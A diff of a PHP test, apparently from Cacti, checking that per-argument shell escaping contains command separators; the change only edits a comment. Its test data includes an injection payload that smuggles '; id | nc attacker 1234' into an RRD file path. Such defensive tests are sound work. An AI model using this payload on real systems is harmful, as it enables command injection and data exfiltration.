@@ -73,7 +73,7 @@ test('per-argument escaping stops separators that a whole-command escape misses'
 	expect($stripped)->toContain('; id');
 	expect($stripped)->toContain('| nc');
 
-	// array_map('cacti_escapeshellarg', ...) is what __rrd_execute actually
+	// array_map(cacti_escapeshellarg(...), ...) is what __rrd_execute actually
 	// applies, and it contains the whole payload in one argument.
 	expect(escapeshellarg($payload))->toBe("'/var/lib/rrd/x.rrd; id | nc attacker 1234'");
 });
